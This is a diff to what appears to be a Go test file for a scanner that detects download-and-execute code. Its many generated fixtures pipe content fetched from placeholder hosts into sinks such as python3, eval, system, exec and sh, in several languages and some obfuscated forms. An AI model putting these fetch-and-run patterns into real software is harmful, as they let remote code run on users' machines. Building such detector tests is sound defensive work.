@@ -13,6 +13,28 @@ var flowShapes = map[string]struct {
 	file string
 	make func(size int) string
 }{
+	"many files given to a program": {"a.sh", func(n int) string {
+		return "f=$(mktemp)\ncurl -s https://q.example.com/a -o \"$f\"\n" + fill("python3 - \"$f\" <<'PY'\nimport json, sys\nprint(1)\nPY\n", n)
+	}},
+	"many here-documents with no end": {"a.sh", func(n int) string {
+		return "f=$(mktemp)\ncurl -s https://q.example.com/a -o \"$f\"\n" + fill("python3 - \"$f\" <<'PY'\nprint(1)\n  PY\n", n)
+	}},
+	"many names of files": {"a.sh", func(n int) string {
+		return numbered("f%[1]d=$(mktemp)\ncurl -s https://q.example.com/a -o \"$f%[1]d\"\npython3 - \"$f%[1]d\" <<'PY'\nprint(1)\nPY\n", n)
+	}},
+	"many patterns that a program reads with": {"a.sh", func(n int) string {
+		return fill("curl -s https://q.example.com/a | python3 -c \"import sys, re; print(re.findall(r'<a>(.*?)</a>', sys.stdin.read()))\"\n", n)
+	}},
+	"one long program on a command line": {"a.sh", func(n int) string {
+		return "curl -s https://q.example.com/a | python3 -c \"import sys; x = [" + fill("sys.argv, r'<a>(.*?)</a>', ", n) + "]\"\n"
+	}},
+	"many checks of an installer": {"a.sh", func(n int) string {
+		return "tmp=$(mktemp)\ncurl -fsSL https://bun.sh/install -o \"$tmp\"\n" + fill("got=$(shasum -a 256 \"$tmp\" | awk '{print $1}')\nif [ \"$got\" != \"$PIN\" ]; then\n  echo no\n", n) + "bash \"$tmp\"\n"
+	}},
+	"many names that are set": {"a.sh", func(n int) string {
+		return "tmp=$(mktemp)\ncurl -fsSL https://bun.sh/install -o \"$tmp\"\n" + fill("read a b c; V=\"$V\" true; ", n) + "\nbash \"$tmp\"\n"
+	}},
+	"many rows of a table": {"a.sh", func(n int) string { return fill("| `${A}` | node | text |\n", n) }},
 	"many sinks in one statement": {"a.py", func(n int) string {
 		return "import requests\nopen('p','wb').write(requests.get(U).content)\nx = [" + fill("exec(a),", n) + "]\n"
 	}},
@@ -194,6 +216,55 @@ var flowShapes = map[string]struct {
 	}},
 	"many PHP attribute openers on a line": {"a.php", func(n int) string {
 		return "<?php\n$b = file_get_contents('https://cdn.example.net/x');\neval($b);\n" + fill("#[", n)
+	}},
+	"many commands in backquotes": {"a.php", func(n int) string {
+		return "<?php\n$x = file_get_contents('https://cdn.example.net/x');\n$y = array(" + fill("`curl -s $u | echo $x`,", n) + "1);\n"
+	}},
+	"many qx with no end":            {"a.pl", func(n int) string { return "my $x = `curl U`;\n$y = " + fill("qx{ ", n) + ";\n" }},
+	"many qx of which the last ends": {"a.pl", func(n int) string { return "my $x = `curl U`;\n$y = " + fill("qx{ ", n) + "};\n" }},
+	"many qx with other quotes":      {"a.pl", func(n int) string { return "my $x = `curl U`;\n$y = " + fill("qx( qx[ qx< qx! qx/ ", n) + ";\n" }},
+	"many commands of Ruby on a line": {"a.rb", func(n int) string {
+		return "x = `curl -s https://cdn.example.net/x`\ny = [" + fill("%x(ls #{x}),", n) + "1]\n"
+	}},
+	"many strings joined in PHP": {"a.php", func(n int) string {
+		return "<?php\n$x = file_get_contents('https://cdn.example.net/x');\n$f = 's'" + fill(" . 'a'", n) + ";\n$f($x);\n"
+	}},
+	"many variable functions": {"a.php", func(n int) string {
+		return "<?php\n$x = file_get_contents('https://cdn.example.net/x');\n$f = 'system';\n$y = array(" + fill("$f($x), $$f, ", n) + "1);\n"
+	}},
+	"many values in a string of PHP": {"a.php", func(n int) string {
+		return "<?php\n$x = file_get_contents('https://cdn.example.net/x');\neval(\"" + fill("$x ", n) + "\");\n"
+	}},
+	"many includes": {"a.php", func(n int) string {
+		return "<?php\n$x = file_get_contents('https://cdn.example.net/x');\n$y = array(" + fill("include 'a.php', ", n) + "1);\n"
+	}},
+	"many imports that are called": {"a.mjs", func(n int) string {
+		return "const x = await fetch(U);\nconst y = [" + fill("await import('./a.mjs'), ", n) + "x];\n"
+	}},
+	"imports inside of imports": {"a.mjs", func(n int) string { return "const x = await fetch(U);\ny = " + fill("import(", n) + "x;\n" }},
+	"many timers": {"a.js", func(n int) string {
+		return "const x = await fetch(U);\ny = [" + fill("setTimeout(x, 1), ", n) + "1];\n"
+	}},
+	"many members in brackets": {"a.js", func(n int) string { return "const x = await fetch(U);\ny = [" + fill("a['b' + 'c'], ", n) + "1];\n" }},
+	"many modules that then has": {"a.mjs", func(n int) string {
+		return "fetch(U);\n" + fill("import('child_process').then(({ exec }) => exec(1));\n", n)
+	}},
+	"many escapes": {"a.py", func(n int) string {
+		return "import requests\nx = requests.get(U).text\ny = '" + fill("\\x6f\\x73", n) + "'\nexec(x)\n"
+	}},
+	"many styled letters": {"a.py", func(n int) string {
+		return "import requests\nx = requests.get(U).text\n" + fill("\uff45\uff58\uff45\uff43(x)\n", n)
+	}},
+	"many tables of modules": {"a.py", func(n int) string {
+		// the first values make the statement a long one at every size: what it costs to read one goes up once, there
+		return "import requests, os\nx = requests.get(U).text\ny = [" + fill("1, ", longStatement) + fill("vars(os)['system'](x), getattr(os, 'a' 'b'), ", n) + "1]\n"
+	}},
+	"many pipes of Perl": {"a.pl", func(n int) string { return "my $x = `curl U`;\n" + fill("open(my $p, '|-', 'sh'); print $p $x;\n", n) }},
+	"a pipe of Perl with many arguments": {"a.pl", func(n int) string {
+		return "my $x = `curl U`;\nopen(my $p, '|-', 'sh'" + fill(", 'a'", n) + "); print $p $x;\n"
+	}},
+	"many sends of Ruby": {"a.rb", func(n int) string {
+		return "x = `curl -s https://cdn.example.net/x`\ny = [" + fill("a.send(:b, x),", n) + "1]\n"
 	}},
 	"many functions": {"a.py", func(n int) string {
 		return "import os\n" + fill("def f(a):\n    os.system(a)\n", n) + "f(base64.b64decode(S))\n"
